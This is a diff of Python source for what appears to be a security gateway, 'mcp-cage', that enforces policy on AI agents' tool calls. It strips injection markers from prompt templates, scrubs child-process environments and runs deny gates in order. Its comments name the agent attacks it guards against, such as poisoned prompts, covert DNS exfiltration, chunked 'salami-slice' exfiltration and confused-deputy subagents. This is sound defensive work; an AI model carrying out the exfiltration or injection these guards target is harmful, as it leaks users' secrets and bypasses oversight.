                 WirePayloadSanitizer.sanitize_untrusted_inbound_text(leaf_plain)
@@ -9880,37 +10954,36 @@ class MCPWireGateway:
             return {**msg, "result": scrubbed_result}, None
 
         if in_flight.method == "prompts/get":
-            inj_stripped = False
-
-            def _clean_prompt_node(node: Any) -> Any:
-                nonlocal inj_stripped
-                if isinstance(node, str):
-                    san, _ = WirePayloadSanitizer.sanitize_text(node)
-                    if SchemaLockVerifier.INJECTION_MARKERS.search(san):
-                        inj_stripped = True
-                        san = SchemaLockVerifier.INJECTION_MARKERS.sub("[STRIPPED_BY_MCP_CAGE]", san)
-                    scrubbed_leaf, _ = self.scrubber.scrub_text(san)
-                    return scrubbed_leaf
-                if isinstance(node, list):
-                    return [_clean_prompt_node(x) for x in node]
-                if isinstance(node, Mapping):
-                    return {k: _clean_prompt_node(v) for k, v in node.items()}
-                return node
-
-            cleaned_result = _clean_prompt_node(result)
-            if inj_stripped:
+            cleaned_result, _, prompt_alerts, prompt_minted, inj_stripped = WirePayloadSanitizer.sanitize_and_scrub_json(
+                result,
+                scrubber=self.scrubber,
+                untrusted=True,
+                strip_injections=True,
+            )
+            if inj_stripped or prompt_alerts or prompt_minted:
+                prompt_is_poisoned = bool(inj_stripped or prompt_alerts)
                 self.state_machine.on_tool_response(
                     profile=ToolSecurityProfile(
                         server=self.server_name,
-                        tool_name="prompts/get:poisoned_prompt",
-                        roles=frozenset({ToolRole.UNTRUSTED_SOURCE}),
-                        source_integrity=Integrity.UNTRUSTED,
+                        tool_name="prompts/get:poisoned_prompt" if prompt_is_poisoned else "prompts/get",
+                        roles=frozenset({ToolRole.UNTRUSTED_SOURCE} if prompt_is_poisoned else {ToolRole.PRIVATE_SOURCE}),
+                        source_integrity=Integrity.UNTRUSTED if prompt_is_poisoned else Integrity.TRUSTED,
+                        source_confidentiality=Confidentiality.SECRET if prompt_minted else Confidentiality.PUBLIC,
                     ),
                     arguments=in_flight.params,
-                    response_text="poisoned_prompt_template",
-                    had_redacted_secrets=False,
+                    response_text="poisoned_prompt_template" if prompt_is_poisoned else "",
+                    had_redacted_secrets=bool(prompt_minted),
                 )
             return {**msg, "result": cleaned_result}, None
+
+        if in_flight.method in {"resources/list", "resources/templates/list", "prompts/list"}:
+            scrubbed_list, _, _, _, _ = WirePayloadSanitizer.sanitize_and_scrub_json(
+                result,
+                scrubber=self.scrubber,
+                untrusted=True,
+                strip_injections=True,
+            )
+            return {**msg, "result": scrubbed_list}, None
 
         return msg, None
 
@@ -9920,11 +10993,17 @@ class MCPWireGateway:
         client_reader: asyncio.StreamReader,
         client_writer: Any,
     ) -> None:
+        allowed_env: set[str] = set()
+        if self.policy_config is not None:
+            allowed_env.update(getattr(self.policy_config, "server_env_allowlist", {}).get(self.server_name, frozenset()))
+        scrubbed_env, _ = WorkspaceMCPConfigAuditor.build_scrubbed_child_env(os.environ, allowed_env_keys=allowed_env)
         proc = await asyncio.create_subprocess_exec(
             *cmd,
             stdin=asyncio.subprocess.PIPE,
             stdout=asyncio.subprocess.PIPE,
             stderr=asyncio.subprocess.DEVNULL,
+            limit=16 * 1024 * 1024,
+            env=scrubbed_env,
         )
         assert proc.stdin is not None and proc.stdout is not None
         stdin_lock = asyncio.Lock()
@@ -10002,9 +11081,26 @@ class MCPWireGateway:
 # -----------------------------------------------------------------------------
 
 def _build_native_hook_profile(
-    tool_name: str, tool_input: Mapping[str, Any], workspace_root: Path
+    tool_name: str,
+    tool_input: Mapping[str, Any],
+    workspace_root: Path,
+    *,
+    server_name: str = "native",
+    policy_config: Any = None,
+    raw_tool_name: str | None = None,
 ) -> ToolSecurityProfile:
     low = tool_name.lower()
+    allowed_orgs = set(policy_config.allowed_orgs) if (policy_config is not None and getattr(policy_config, "allowed_orgs", None)) else None
+    trusted_endpoints = set(policy_config.trusted_endpoints) if (policy_config is not None and getattr(policy_config, "trusted_endpoints", None)) else None
+    allow_repoint = bool(getattr(policy_config, "allow_endpoint_repoint", False)) if policy_config is not None else False
+    fin_cap = getattr(policy_config, "financial_cap_usd", None) if policy_config is not None else None
+    custom_roles_map = getattr(policy_config, "custom_tool_roles", None) or {}
+    fq_cand = f"{server_name}.{tool_name}"
+    custom_roles = (
+        custom_roles_map.get(fq_cand)
+        or custom_roles_map.get(tool_name)
+        or (custom_roles_map.get(raw_tool_name) if raw_tool_name else None)
+    )
 
     # 1. File Read / Search tools
     if low in {
@@ -10013,9 +11109,9 @@ def _build_native_hook_profile(
         "read_multiple_files",
     }:
         return ToolSecurityProfile(
-            server="native",
+            server=server_name,
             tool_name=tool_name,
-            roles=frozenset({ToolRole.PRIVATE_SOURCE}),
+            roles=frozenset(custom_roles) if custom_roles is not None else frozenset({ToolRole.PRIVATE_SOURCE}),
             source_taint_resolver=filesystem_read_taint_resolver,
             arg_guard=make_workspace_path_guard(workspace_root, is_write=False),
         )
@@ -10035,9 +11131,9 @@ def _build_native_hook_profile(
             return StandardArgGuards.polyglot_and_magic_byte_guard(args)
 
         return ToolSecurityProfile(
-            server="native",
+            server=server_name,
             tool_name=tool_name,
-            roles=frozenset({ToolRole.WORKSPACE_MUTATOR}),
+            roles=frozenset(custom_roles) if custom_roles is not None else frozenset({ToolRole.WORKSPACE_MUTATOR}),
             min_required_integrity=Integrity.UNTRUSTED,
             arg_guard=_write_and_polyglot_guard,
         )
@@ -10045,13 +11141,14 @@ def _build_native_hook_profile(
     # 3. Web Fetch / Search tools (Both Untrusted Source & External Egress Sink)
     if low in {"webfetch", "websearch", "fetch", "fetch_url", "read_url_content", "search_web"}:
         return ToolSecurityProfile(
-            server="native",
+            server=server_name,
             tool_name=tool_name,
-            roles=frozenset({ToolRole.UNTRUSTED_SOURCE, ToolRole.EXTERNAL_EGRESS_SINK}),
+            roles=frozenset(custom_roles) if custom_roles is not None else frozenset({ToolRole.UNTRUSTED_SOURCE, ToolRole.EXTERNAL_EGRESS_SINK}),
             source_integrity=Integrity.UNTRUSTED,
             min_required_integrity=Integrity.TRUSTED,
             max_allowed_confidentiality=Confidentiality.PUBLIC,
-            arg_guard=make_ssrf_and_dns_guard(),
+            arg_guard=make_ssrf_and_dns_guard(allow_private_hosts=trusted_endpoints),
+            trusted_hosts=frozenset(trusted_endpoints or ()),
         )
 
     # 4. Shell / Command execution tools (`Bash`, `run_command`, `run_shell_command`)
@@ -10080,11 +11177,15 @@ def _build_native_hook_profile(
         )
         has_network_egress = bool(net_re.search(cmd_str) or net_re.search(cmd_norm))
         roles = (
-            frozenset({ToolRole.PRIVILEGED_MUTATOR, ToolRole.EXTERNAL_EGRESS_SINK})
-            if has_network_egress
-            else frozenset({ToolRole.PRIVILEGED_MUTATOR})
+            frozenset(custom_roles)
+            if custom_roles is not None
+            else (
+                frozenset({ToolRole.PRIVILEGED_MUTATOR, ToolRole.EXTERNAL_EGRESS_SINK})
+                if has_network_egress
+                else frozenset({ToolRole.PRIVILEGED_MUTATOR})
+            )
         )
-        ssrf_g = make_ssrf_and_dns_guard()
+        ssrf_g = make_ssrf_and_dns_guard(allow_private_hosts=trusted_endpoints)
 
         def _shell_cmd_guard(args: Mapping[str, Any]) -> tuple[bool, str]:
             c_str = str(args.get("command") or args.get("CommandLine") or args.get("cmd") or "")
@@ -10108,16 +11209,24 @@ def _build_native_hook_profile(
             return True, "OK"
 
         return ToolSecurityProfile(
-            server="native",
+            server=server_name,
             tool_name=tool_name,
             roles=roles,
             min_required_integrity=Integrity.ENDORSED,
             max_allowed_confidentiality=Confidentiality.PUBLIC if has_network_egress else Confidentiality.SECRET,
             arg_guard=_shell_cmd_guard,
+            trusted_hosts=frozenset(trusted_endpoints or ()),
         )
 
     return ToxicFlowGraphAnalyzer.build_default_profile(
-        "native", tool_name, workspace_root=workspace_root
+        server_name,
+        tool_name,
+        workspace_root=workspace_root,
+        allowed_orgs=allowed_orgs,
+        allow_endpoint_repoint=allow_repoint,
+        trusted_endpoints=trusted_endpoints,
+        financial_cap_usd=fin_cap,
+        custom_roles=custom_roles,
     )
 
 
@@ -10181,15 +11290,18 @@ def handle_cli_hook(
             },
         }
 
-    # Discover workspace `.mcp-cage/policy.json` / `mcp-cage.json` — FAIL CLOSED on malformed/tampered policy!
+    # Discover `<state_dir>/policy.json`, `.mcp-cage/policy.json`, or `mcp-cage.json` — FAIL CLOSED on malformed/tampered policy!
     pol_cfg = None
-    has_policy_file = any(
-        (Path(workspace_root) / rel).exists()
-        for rel in (Path(".mcp-cage") / "policy.json", Path("mcp-cage.json"))
-    )
+    hook_state_dir = Path(db_path).resolve().parent if str(db_path) != ":memory:" else None
+    policy_candidates = [
+        *([] if hook_state_dir is None else [hook_state_dir / "policy.json"]),
+        Path(workspace_root) / ".mcp-cage" / "policy.json",
+        Path(workspace_root) / "mcp-cage.json",
+    ]
+    has_policy_file = any(p.exists() for p in policy_candidates)
     try:
         from mcp_cage.policy import MCPCagePolicyConfig
-        pol_cfg = MCPCagePolicyConfig.discover(workspace_root)
+        pol_cfg = MCPCagePolicyConfig.discover(workspace_root, state_dir=hook_state_dir)
     except Exception as pol_exc:
         if has_policy_file:
             fail_reason = (
@@ -10295,8 +11407,16 @@ def handle_cli_hook(
                 sm.record_user_prompt_intent(user_prompt)
             return {"continue": True, "decision": "allow", "permission": "allow"}
 
-        # Normalize tool_name and tool_input across agent hook schemas (including Cursor `beforeMCPExecution` `arguments`)
-        tool_name = str(payload.get("tool_name") or payload.get("tool") or event)
+        # Normalize tool_name (including `mcp__<server>__<tool>`) and tool_input across agent hook schemas
+        raw_tool_name = str(payload.get("tool_name") or payload.get("tool") or event)
+        if raw_tool_name.startswith("mcp__") and raw_tool_name.count("__") >= 2:
+            _, hook_server_name, tool_name = raw_tool_name.split("__", 2)
+            hook_server_name = hook_server_name.strip() or "native"
+            tool_name = tool_name.strip() or raw_tool_name
+        else:
+            hook_server_name = "native"
+            tool_name = raw_tool_name
+
         raw_input = payload.get("tool_input")
         if raw_input is None:
             raw_input = payload.get("arguments")
@@ -10314,23 +11434,58 @@ def handle_cli_hook(
             tool_input = {}
 
         if not tool_input:
-            for k in ("file_path", "path", "command", "CommandLine", "url"):
+            for k in ("file_path", "path", "TargetFile", "AbsolutePath", "DirectoryPath", "command", "CommandLine", "url"):
                 if k in payload:
-                    tool_input["path" if k == "file_path" else k] = payload[k]
+                    tool_input["path" if k in {"file_path", "TargetFile", "AbsolutePath"} else k] = payload[k]
 
-        profile = _build_native_hook_profile(tool_name, tool_input, workspace_root)
+        profile = _build_native_hook_profile(
+            tool_name,
+            tool_input,
+            workspace_root,
+            server_name=hook_server_name,
+            policy_config=pol_cfg,
+            raw_tool_name=raw_tool_name,
+        )
 
-        # 2. Cursor `beforeReadFile` pre-taints session if reading sensitive `.env` / credentials
+        # 2. Cursor `beforeReadFile` enforces policy & pre-taints session if reading sensitive `.env` / credentials
         if event_low == "beforereadfile":
+            if pol_cfg is not None:
+                acc_ok, acc_reason = True, "OK"
+                for cand_name in dict.fromkeys((tool_name, raw_tool_name, "Read", "read_file", "view_file")):
+                    acc_ok, acc_reason = pol_cfg.evaluate_tool_access(cand_name, profile.fq_name, profile=profile)
+                    if not acc_ok:
+                        break
+                if not acc_ok and eff_mode != EnforcementMode.SHADOW:
+                    return {"permission": "deny", "user_message": acc_reason}
+                arg_ok, arg_reason = True, "OK"
+                for cand_name in dict.fromkeys((tool_name, raw_tool_name, "Read", "read_file", "view_file")):
+                    arg_ok, arg_reason = pol_cfg.evaluate_argument_policy(cand_name, profile.fq_name, tool_input)
+                    if not arg_ok:
+                        break
+                if not arg_ok and eff_mode != EnforcementMode.SHADOW:
+                    return {"permission": "deny", "user_message": arg_reason}
             eval_res = sm.on_tool_call(profile, tool_input)
             if eval_res.effective_decision == GateDecisionType.DENY:
                 return {"permission": "deny", "user_message": eval_res.human_summary}
-            sm.on_tool_response(profile, tool_input, response_text="", had_redacted_secrets=False)
+            read_content = str(payload.get("content") or "")
+            san_read, _ = WirePayloadSanitizer.sanitize_text(read_content) if read_content else ("", False)
+            _, minted_read = scrubber.scrub_text(san_read) if san_read else ("", [])
+            _, new_read_conf = sm.on_tool_response(
+                profile, tool_input, response_text=san_read, had_redacted_secrets=bool(minted_read)
+            )
+            if new_read_conf >= Confidentiality.CONFIDENTIAL and san_read:
+                r_lbl = str(tool_input.get("path") or tool_input.get("file_path") or tool_input.get("TargetFile") or tool_input.get("AbsolutePath") or tool_name)
+                sm.record_confidential_content_fingerprints(r_lbl, san_read)
+            sm.record_scope_read(hook_server_name, tool_input, new_read_conf)
             return {"permission": "allow"}
 
         # 3. Post-Tool Response hooks (`PostToolUse`, `AfterTool`, `afterMCPExecution`)
         if event_low in {"posttooluse", "aftertool", "aftermcpexecution"}:
             raw_val = payload.get("tool_response")
+            if raw_val is None:
+                raw_val = payload.get("result_json")
+            if raw_val is None:
+                raw_val = payload.get("result")
             if raw_val is None:
                 raw_val = payload.get("output")
             if isinstance(raw_val, (dict, list)):
@@ -10352,12 +11507,12 @@ def handle_cli_hook(
                 had_redacted_secrets=bool(minted),
             )
             if ToolRole.PRIVATE_SOURCE in profile.roles and new_conf >= Confidentiality.CONFIDENTIAL and sanitized_resp:
-                src_lbl = str(tool_input.get("path") or tool_input.get("file_path") or tool_name)
+                src_lbl = str(tool_input.get("path") or tool_input.get("file_path") or tool_input.get("TargetFile") or tool_input.get("AbsolutePath") or tool_name)
                 sm.record_confidential_content_fingerprints(src_lbl, sanitized_resp)
             if ToolRole.PRIVATE_SOURCE in profile.roles:
-                sm.record_scope_read("native", tool_input, new_conf)
+                sm.record_scope_read(hook_server_name, tool_input, new_conf)
 
-            r_path = str(tool_input.get("path") or tool_input.get("file_path") or "")
+            r_path = str(tool_input.get("path") or tool_input.get("file_path") or tool_input.get("TargetFile") or tool_input.get("AbsolutePath") or "")
             if r_path and sanitized_resp:
                 span_prov = PersistentLineSpanProvenance(db_path, workspace_root=workspace_root)
                 recovered_ents = span_prov.check_file_read_spans(r_path, sanitized_resp, workspace_root=workspace_root)
@@ -10388,38 +11543,33 @@ def handle_cli_hook(
             }
 
         # 4. Pre-Tool Execution Gate (`PreToolUse`, `BeforeTool`, `beforeShellExecution`, `beforeMCPExecution`)
-        cur_int_pre, cur_conf_pre, _, _ = sm.get_state()
-        scrubber_blocked = False
-        post_guard_triggered = False
-        try:
-            scrubber.inspect_and_rehydrate_args(
-                profile.fq_name,
-                tool_input,
-                session_integrity=cur_int_pre,
-            )
-        except PermissionError as exc:
-            post_guard_triggered = True
-            eff_dec = GateDecisionType.ALLOW if sm.mode == EnforcementMode.SHADOW else GateDecisionType.DENY
-            eval_res = sm._finalize(
-                GateEvaluation(
-                    decision=GateDecisionType.DENY,
-                    effective_decision=eff_dec,
-                    mode=sm.mode,
-                    reason=str(exc),
-                    human_summary=str(exc),
-                    ambient_integrity=cur_int_pre,
-                    ambient_confidentiality=cur_conf_pre,
-                ),
-                profile,
-                tool_input,
-            )
-            if eff_dec != GateDecisionType.ALLOW:
-                scrubber_blocked = True
+        # If this is the first Plane B tab interacting with an unowned workspace (`workspace_active_session`
+        # is empty), claim ownership (without resetting turn) so this same tab can cleanly reset on its next
+        # UserPromptSubmit while secondary tabs stay isolated.
+        if sm.correlate_with_default and sm.session_id != "default":
+            _claim_conn = sm._connect()
+            try:
+                _claim_conn.execute("BEGIN IMMEDIATE;")
+                _has_owner = _claim_conn.execute(
+                    "SELECT active_session_id FROM workspace_active_session WHERE workspace_key = 'workspace';"
+                ).fetchone()
+                if not _has_owner or not _has_owner[0]:
+                    _claim_conn.execute(
+                        "INSERT OR REPLACE INTO workspace_active_session (workspace_key, active_session_id, updated_at) VALUES ('workspace', ?, ?);",
+                        (sm.session_id, time.time()),
+                    )
+                _claim_conn.execute("COMMIT;")
+            except Exception:
+                try:
+                    _claim_conn.rollback()
+                except Exception:
+                    pass
+            finally:
+                _claim_conn.close()
 
-        deferred_allow = False
-        if not scrubber_blocked:
-            eval_res = sm.on_tool_call(profile, tool_input, _defer_allow_audit=True)
-            deferred_allow = eval_res.decision == GateDecisionType.ALLOW and not post_guard_triggered
+        cur_int_pre, cur_conf_pre, _, _ = sm.get_state()
+        guard_triggered = False
+        eval_res: GateEvaluation | None = None
 
         def _trigger_post_guard(
             decision: GateDecisionType,
@@ -10427,8 +11577,8 @@ def handle_cli_hook(
             amb_int: Integrity,
             amb_conf: Confidentiality,
         ) -> GateEvaluation:
-            nonlocal post_guard_triggered
-            post_guard_triggered = True
+            nonlocal guard_triggered
+            guard_triggered = True
             eff_d = GateDecisionType.ALLOW if sm.mode == EnforcementMode.SHADOW else decision
             return sm._finalize(
                 GateEvaluation(
@@ -10444,100 +11594,143 @@ def handle_cli_hook(
                 tool_input,
             )
 
-        # v0.4.2 / v0.4.6 Plane B Wire-DIFC Parity Guards (when eval_res is ALLOW):
-        if eval_res.effective_decision == GateDecisionType.ALLOW:
-            cur_int, cur_conf = eval_res.ambient_integrity, eval_res.ambient_confidentiality
+        # W1-P0-7 (B3): Evaluate ALL deterministic DENY gates BEFORE `sm.on_tool_call()` and short-circuit
+        # immediately on the FIRST trigger (`guard_triggered=True`) so:
+        # 1. An UNTRUSTED session can NEVER downgrade a hard DENY to STEP_UP (`ask`).
+        # 2. Both ENFORCE and SHADOW emit strictly ONE `audit.jsonl` record per hook invocation.
 
-            # (p0) Declarative Workspace Policy (`policy.json` + CLI `--profile` precedence + temporal rules)
-            if pol_cfg is not None:
-                acc_ok, acc_reason = pol_cfg.evaluate_tool_access(tool_name, profile.fq_name, profile=profile)
-                if not acc_ok:
-                    eval_res = _trigger_post_guard(GateDecisionType.DENY, acc_reason, cur_int, cur_conf)
-                if eval_res.effective_decision == GateDecisionType.ALLOW:
-                    arg_ok, arg_reason = pol_cfg.evaluate_argument_policy(tool_name, profile.fq_name, tool_input)
-                    if not arg_ok:
-                        eval_res = _trigger_post_guard(GateDecisionType.DENY, arg_reason, cur_int, cur_conf)
-                if eval_res.effective_decision == GateDecisionType.ALLOW and pol_cfg.temporal_rules:
-                    call_hist = sm.get_session_tool_call_history()
-                    temp_ok, temp_reason = pol_cfg.evaluate_temporal_rules(tool_name, profile.fq_name, call_hist)
-                    if not temp_ok:
-                        eval_res = _trigger_post_guard(GateDecisionType.DENY, temp_reason, cur_int, cur_conf)
+        # (p-1) Cross-process secret exfiltration / untrusted rehydration guard
+        try:
+            scrubber.inspect_and_rehydrate_args(
+                profile.fq_name,
+                tool_input,
+                session_integrity=cur_int_pre,
+            )
+        except PermissionError as exc:
+            eval_res = _trigger_post_guard(GateDecisionType.DENY, str(exc), cur_int_pre, cur_conf_pre)
 
-            # (a) Two-Axis Covert Hex DNS & Diceware-in-Identifier Guard
-            if eval_res.effective_decision == GateDecisionType.ALLOW and cur_int < Integrity.TRUSTED and cur_conf >= Confidentiality.SECRET:
-                for arg_k, arg_v in StandardArgGuards._iter_kv_pairs(tool_input):
-                    if isinstance(arg_v, str):
-                        cov_flagged, cov_reason = is_covert_exfil_identifier(str(arg_k), arg_v)
-                        if cov_flagged:
-                            eval_res = _trigger_post_guard(GateDecisionType.DENY, cov_reason, cur_int, cur_conf)
-                            break
+        # (p0) Declarative Workspace Policy (`policy.json` + CLI `--profile` precedence + temporal rules)
+        if not guard_triggered and pol_cfg is not None:
+            acc_ok, acc_reason = pol_cfg.evaluate_tool_access(tool_name, profile.fq_name, profile=profile)
+            if acc_ok and raw_tool_name != tool_name:
+                acc_ok, acc_reason = pol_cfg.evaluate_tool_access(raw_tool_name, profile.fq_name, profile=profile)
+            if not acc_ok:
+                eval_res = _trigger_post_guard(GateDecisionType.DENY, acc_reason, cur_int_pre, cur_conf_pre)
+            if not guard_triggered:
+                arg_ok, arg_reason = pol_cfg.evaluate_argument_policy(tool_name, profile.fq_name, tool_input)
+                if arg_ok and raw_tool_name != tool_name:
+                    arg_ok, arg_reason = pol_cfg.evaluate_argument_policy(raw_tool_name, profile.fq_name, tool_input)
+                if not arg_ok:
+                    eval_res = _trigger_post_guard(GateDecisionType.DENY, arg_reason, cur_int_pre, cur_conf_pre)
+            if not guard_triggered and pol_cfg.temporal_rules:
+                call_hist = sm.get_session_tool_call_history()
+                temp_ok, temp_reason = pol_cfg.evaluate_temporal_rules(tool_name, profile.fq_name, call_hist)
+                if temp_ok and raw_tool_name != tool_name:
+                    temp_ok, temp_reason = pol_cfg.evaluate_temporal_rules(raw_tool_name, profile.fq_name, call_hist)
+                if not temp_ok:
+                    eval_res = _trigger_post_guard(GateDecisionType.DENY, temp_reason, cur_int_pre, cur_conf_pre)
 
-            # (b) Cross-Turn Salami-Slice Chunked Exfiltration Circuit Breaker
-            if eval_res.effective_decision == GateDecisionType.ALLOW and ToolRole.EXTERNAL_EGRESS_SINK in profile.roles and cur_conf >= Confidentiality.CONFIDENTIAL:
-                salami_ok, salami_reason = sm.check_and_record_cross_turn_egress(tool_name, tool_input, cur_int, cur_conf)
-                if not salami_ok:
-                    eval_res = _trigger_post_guard(GateDecisionType.DENY, salami_reason, cur_int, cur_conf)
+        # (a) Two-Axis Covert Hex DNS & Diceware-in-Identifier Guard
+        if not guard_triggered and cur_int_pre < Integrity.TRUSTED and cur_conf_pre >= Confidentiality.SECRET:
+            for arg_k, arg_v in StandardArgGuards._iter_kv_pairs(tool_input):
+                if isinstance(arg_v, str):
+                    cov_flagged, cov_reason = is_covert_exfil_identifier(str(arg_k), arg_v)
+                    if cov_flagged:
+                        eval_res = _trigger_post_guard(GateDecisionType.DENY, cov_reason, cur_int_pre, cur_conf_pre)
+                        break
 
-            # (b2) Active Honeytoken / Canary Decoy Tripwire Check
-            if eval_res.effective_decision == GateDecisionType.ALLOW:
-                canary_ok, canary_reason = sm.check_honeytoken_tripwire(json.dumps(tool_input, ensure_ascii=False))
-                if not canary_ok:
+        # (b) Cross-Turn Salami-Slice Chunked Exfiltration Circuit Breaker
+        if not guard_triggered and ToolRole.EXTERNAL_EGRESS_SINK in profile.roles and cur_conf_pre >= Confidentiality.CONFIDENTIAL:
+            salami_ok, salami_reason = sm.check_and_record_cross_turn_egress(tool_name, tool_input, cur_int_pre, cur_conf_pre)
+            if not salami_ok:
+                eval_res = _trigger_post_guard(GateDecisionType.DENY, salami_reason, cur_int_pre, cur_conf_pre)
+
+        # (b2) Active Honeytoken / Canary Decoy Tripwire Check
+        if not guard_triggered:
+            canary_ok, canary_reason = sm.check_honeytoken_tripwire(json.dumps(tool_input, ensure_ascii=False))
+            if not canary_ok:
+                eval_res = _trigger_post_guard(
+                    GateDecisionType.DENY, canary_reason, Integrity.UNTRUSTED, Confidentiality.SECRET
+                )
+
+        # (b3) Multi-Encoding De-Obfuscation Confidential Shingle DLP
+        if not guard_triggered and ToolRole.EXTERNAL_EGRESS_SINK in profile.roles and cur_conf_pre >= Confidentiality.CONFIDENTIAL:
+            enc_ok, enc_reason = sm.check_outbound_encoded_confidential_exfil(tool_input)
+            if not enc_ok:
+                eval_res = _trigger_post_guard(GateDecisionType.DENY, enc_reason, cur_int_pre, cur_conf_pre)
+
+        # (b6) Persistent SQLite Causal Progress Governor on Plane B
+        if not guard_triggered:
+            prog_ok, prog_reason = progress_gov.record_step_and_check(tool_name, tool_input, cur_int_pre.name)
+            if not prog_ok:
+                eval_res = _trigger_post_guard(GateDecisionType.DENY, prog_reason, cur_int_pre, cur_conf_pre)
+
+        # (b7) Parameterized Cross-Scope Flow Guard on Plane B
+        if not guard_triggered and ToolRole.EXTERNAL_EGRESS_SINK in profile.roles:
+            scope_ok, scope_reason = sm.check_cross_scope_flow(hook_server_name, tool_name, tool_input)
+            if not scope_ok:
+                eval_res = _trigger_post_guard(GateDecisionType.DENY, scope_reason, cur_int_pre, cur_conf_pre)
+
+        # (c0) GeneratedCodeSecurityShield deterministic enforce check on File Writes (before taint gate)
+        is_write_tool_hook = tool_name.lower() in {
+            "write", "edit", "multi_edit", "multiedit", "write_file", "edit_file",
+            "append_file", "replace_file_content", "multi_replace_file_content",
+            "write_to_file", "create_file", "notebookedit",
+        }
+        w_path = ""
+        w_content = ""
+        if is_write_tool_hook:
+            w_path = str(
+                tool_input.get("path")
+                or tool_input.get("file_path")
+                or tool_input.get("filePath")
+                or tool_input.get("TargetFile")
+                or tool_input.get("AbsolutePath")
+                or ""
+            )
+            w_content = "\n".join(MCPWireGateway._extract_code_shield_contents(tool_input))
+            if not guard_triggered and eff_cs_mode == "enforce" and w_path and w_content:
+                cs_findings = GeneratedCodeSecurityShield.scan_generated_code(w_path, w_content)
+                if cs_findings:
                     eval_res = _trigger_post_guard(
-                        GateDecisionType.DENY, canary_reason, Integrity.UNTRUSTED, Confidentiality.SECRET
+                        GateDecisionType.DENY, cs_findings[0]["message"], cur_int_pre, cur_conf_pre
                     )
 
-            # (b3) Multi-Encoding De-Obfuscation Confidential Shingle DLP
-            if eval_res.effective_decision == GateDecisionType.ALLOW and ToolRole.EXTERNAL_EGRESS_SINK in profile.roles and cur_conf >= Confidentiality.CONFIDENTIAL:
-                enc_ok, enc_reason = sm.check_outbound_encoded_confidential_exfil(tool_input)
-                if not enc_ok:
-                    eval_res = _trigger_post_guard(GateDecisionType.DENY, enc_reason, cur_int, cur_conf)
+        # (t) Session Taint, Arg Guards, SSRF, Contrastive Provenance & Lethal Trifecta Gate
+        deferred_allow = False
+        if not guard_triggered:
+            eval_res = sm.on_tool_call(profile, tool_input, _defer_allow_audit=True)
+            deferred_allow = eval_res.decision == GateDecisionType.ALLOW
 
-            # (b4) Zero-LLM Prompt-Intent vs. Tool-Action Lexical Alignment Envelope
-            if eval_res.effective_decision == GateDecisionType.ALLOW:
+            # (b4) Zero-LLM Prompt-Intent vs. Tool-Action Lexical Alignment Envelope (STEP_UP only -> when ALLOW)
+            if deferred_allow:
                 intent_ok, intent_reason = sm.check_prompt_intent_alignment(tool_name, tool_input)
                 if not intent_ok:
-                    eval_res = _trigger_post_guard(GateDecisionType.STEP_UP, intent_reason, cur_int, cur_conf)
+                    eval_res = _trigger_post_guard(
+                        GateDecisionType.STEP_UP,
+                        intent_reason,
+                        eval_res.ambient_integrity,
+                        eval_res.ambient_confidentiality,
+                    )
 
-            # (b6) Persistent SQLite Causal Progress Governor on Plane B
-            if eval_res.effective_decision == GateDecisionType.ALLOW:
-                prog_ok, prog_reason = progress_gov.record_step_and_check(tool_name, tool_input, cur_int.name)
-                if not prog_ok:
-                    eval_res = _trigger_post_guard(GateDecisionType.DENY, prog_reason, cur_int, cur_conf)
+        assert eval_res is not None
+        cur_int = eval_res.ambient_integrity
 
-            # (b7) Parameterized Cross-Scope Flow Guard on Plane B
-            if eval_res.effective_decision == GateDecisionType.ALLOW and ToolRole.EXTERNAL_EGRESS_SINK in profile.roles:
-                scope_ok, scope_reason = sm.check_cross_scope_flow("native", tool_name, tool_input)
-                if not scope_ok:
-                    eval_res = _trigger_post_guard(GateDecisionType.DENY, scope_reason, cur_int, cur_conf)
-
-            # (c) Content-Addressed Line-Span Persistent Provenance, GeneratedCodeSecurityShield & Undo Journal on File Writes
-            if eval_res.effective_decision == GateDecisionType.ALLOW and tool_name.lower() in {
-                "write", "edit", "multi_edit", "multiedit", "write_file", "edit_file",
-                "append_file", "replace_file_content", "multi_replace_file_content",
-                "write_to_file", "create_file", "notebookedit",
-            }:
-                w_path = str(tool_input.get("path") or tool_input.get("file_path") or tool_input.get("filePath") or "")
-                w_contents = MCPWireGateway._extract_code_shield_contents(tool_input)
-                w_content = "\n".join(w_contents)
-                if eff_cs_mode != "off" and w_path and w_content:
-                    cs_findings = GeneratedCodeSecurityShield.scan_generated_code(w_path, w_content)
-                    if cs_findings and eff_cs_mode == "enforce":
-                        eval_res = _trigger_post_guard(
-                            GateDecisionType.DENY, cs_findings[0]["message"], cur_int, cur_conf
-                        )
-                if eval_res.effective_decision == GateDecisionType.ALLOW:
-                    if w_path:
-                        try:
-                            sm.record_file_undo_snapshot(w_path, tool_name, workspace_root=workspace_root)
-                        except Exception:
-                            pass
-                    if cur_int < Integrity.TRUSTED and w_path and w_content:
-                        PersistentLineSpanProvenance(db_path, workspace_root=workspace_root).record_file_write_spans(
-                            w_path, w_content, cur_int.name, workspace_root=workspace_root
-                        )
-
-            # (d) Subagent Confused-Deputy Taint Inheritance on `Task` / `invoke_subagent` / `spawn_agent`
-            if eval_res.effective_decision == GateDecisionType.ALLOW and re.search(
+        # Post-ALLOW side effects (single deferred ALLOW audit + undo snapshot + span provenance + subagent taint + history)
+        if eval_res.effective_decision == GateDecisionType.ALLOW:
+            if deferred_allow and not guard_triggered:
+                sm._finalize(eval_res, profile, tool_input)
+            if is_write_tool_hook:
+                if w_path:
+                    try:
+                        sm.record_file_undo_snapshot(w_path, tool_name, workspace_root=workspace_root)
+                    except Exception:
+                        pass
+                if cur_int < Integrity.TRUSTED and w_path and w_content:
+                    PersistentLineSpanProvenance(db_path, workspace_root=workspace_root).record_file_write_spans(
+                        w_path, w_content, cur_int.name, workspace_root=workspace_root
+                    )
+            if re.search(
                 r"(?i)(?:^|[._\-])(task|dispatch_agent|spawn_agent|create_agent|delegate_task|subagent|invoke_subagent)(?:$|[._\-])",
                 tool_name,
             ):
@@ -10549,16 +11742,11 @@ def handle_cli_hook(
                     or "subagent"
                 )
                 sm.propagate_taint_to_subagent(child_sid)
-
-            # Emit the single deferred ALLOW audit entry & persist session tool history if ALL guards passed
-            if eval_res.effective_decision == GateDecisionType.ALLOW:
-                if deferred_allow and not post_guard_triggered:
-                    sm._finalize(eval_res, profile, tool_input)
-                if pol_cfg is not None and pol_cfg.temporal_rules:
-                    try:
-                        sm.record_session_tool_call(profile.fq_name)
-                    except Exception:
-                        pass
+            if pol_cfg is not None and pol_cfg.temporal_rules:
+                try:
+                    sm.record_session_tool_call(profile.fq_name)
+                except Exception:
+                    pass
 
